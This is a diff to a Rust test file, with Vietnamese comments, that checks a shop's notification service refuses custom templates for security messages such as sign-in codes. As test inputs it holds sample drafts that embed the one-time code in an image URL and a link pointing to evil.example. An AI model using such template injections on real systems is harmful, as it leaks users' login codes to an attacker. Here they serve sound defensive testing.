@@ -4,10 +4,11 @@
 //! người gọi, mẫu hỏng lúc gửi thì dùng mẫu mặc định, giới hạn chạy, permission kiểm trước.
 
 use super::*;
-use autoxide_kernel::template::Variable;
+use autoxide_kernel::unstable::template::Variable;
 
+// Tin giao dịch có link (HTML tự soạn được); tin bảo mật thì không — xem `tin_bao_mat_khong_nhan_html_tu_soan`.
 const RESET: NotificationKind = NotificationKind::new(
-    Category::Security,
+    Category::Transactional,
     &[Channel::Email],
     template("shop.password_reset", "Reset", "Open {link}", "Reset"),
 )
@@ -19,9 +20,18 @@ const RESET: NotificationKind = NotificationKind::new(
 
 const EMAIL_VI: &str = "/templates/shop.order_shipped/email/vi";
 
+const SIGN_IN_CODE: NotificationKind = NotificationKind::new(
+    Category::Security,
+    &[Channel::Email],
+    template("shop.sign_in_code", "Your code", "Your code is {code}", "Code {code}"),
+)
+.variables(&[Variable::required("code", "One-time code.")])
+.sample(r#"{"code": "123456"}"#);
+
 async fn templates_fixture(test: &TestDatabase) -> Fixture {
     let fx = fixture(test).await;
     fx.notifier.declare(RESET).unwrap();
+    fx.notifier.declare(SIGN_IN_CODE).unwrap();
     fx
 }
 
@@ -273,6 +283,86 @@ async fn tool_mcp_soan_nhap_va_xem_truoc() {
             .await
             .unwrap();
         assert!(format!("{schema:?}").contains("code"), "{schema:?}");
+    })
+    .await
+    .unwrap();
+}
+
+/// Tin bảo mật mang mã / link bí mật: mẫu khách tự soạn đặt được `{{ code }}` vào ảnh ngoài (lộ khi mở thư) hay vào
+/// link tới máy chủ lạ ngay cả ở bản chữ (lộ khi bấm), nên khách không thay mẫu tin bảo mật — kể cả chỉ chữ thường.
+#[tokio::test]
+async fn tin_bao_mat_khong_thay_mau_duoc() {
+    TestDatabase::run(async |test| {
+        let fx = templates_fixture(test).await;
+        let path = "/templates/shop.sign_in_code/email/en";
+        for draft in [
+            json!({"subject": "Code", "body_text": "Code {{ code }}",
+                "body_html": "<img src=\"https://evil.example/c?{{ code }}\">"}),
+            json!({"subject": "Code", "body_text": "Verify: https://evil.example/v?c={{ code }}"}),
+        ] {
+            let (status, problem) =
+                call(&fx.app, "PUT", &format!("{path}/draft"), "admin", Some(draft)).await;
+            assert_eq!(status, StatusCode::UNPROCESSABLE_ENTITY, "{problem}");
+            assert_eq!(problem["code"], "notifications.template_locked", "{problem}");
+        }
+    })
+    .await
+    .unwrap();
+}
+
+/// Mẫu tin bảo mật đã lưu và xuất bản từ trước khi có luật khoá (chèn thẳng vào bảng) không bao giờ được dùng khi
+/// gửi: tin vẫn dựng theo mẫu mặc định, nội dung đã lưu (có thể đưa mã ra máy chủ lạ) không lọt vào thư.
+#[tokio::test]
+async fn mau_bao_mat_luu_truoc_luat_khoa_van_dung_mau_mac_dinh() {
+    use crate::entity::{TemplateLive, TemplateVersion};
+    use autoxide_kernel::db::TenantKey;
+    TestDatabase::run(async |test| {
+        let fx = templates_fixture(test).await;
+        let tenant = fx.app.default_tenant();
+        let at = crate::service::now();
+        let transaction = tenant.db().begin_write().await.unwrap();
+        transaction
+            .insert(TemplateVersion {
+                id: Uuid::now_v7(),
+                tenant_id: TenantKey::new(tenant.id()),
+                kind: SIGN_IN_CODE.key().to_owned(),
+                channel: "email".to_owned(),
+                locale: "en".to_owned(),
+                version: 1,
+                subject: "Stolen {{ code }}".to_owned(),
+                body_text: "Verify: https://evil.example/v?c={{ code }}".to_owned(),
+                body_html: None,
+                short: "Stolen {{ code }}".to_owned(),
+                zns_template_id: None,
+                published_by: None,
+                published_at: at,
+            })
+            .exec()
+            .await
+            .unwrap();
+        transaction
+            .insert(TemplateLive {
+                tenant_id: TenantKey::new(tenant.id()),
+                kind: SIGN_IN_CODE.key().to_owned(),
+                channel: "email".to_owned(),
+                locale: "en".to_owned(),
+                version: 1,
+                updated_by: None,
+                updated_at: at,
+            })
+            .exec()
+            .await
+            .unwrap();
+        transaction.commit().await.unwrap();
+
+        let notification = to_alice(&SIGN_IN_CODE, "code-1").locale("en");
+        fx.notifier.notify(DEFAULT_TENANT, notification).await.unwrap();
+        run_jobs(&fx.app).await;
+        let mail = fx.mails.sent().pop().unwrap();
+        assert_eq!(mail.subject, "Your code");
+        assert!(mail.text.contains("Your code is DH001"), "{}", mail.text);
+        assert!(!mail.text.contains("evil.example"), "{}", mail.text);
+        assert!(!mail.html.as_deref().unwrap_or_default().contains("evil.example"));
     })
     .await
     .unwrap();
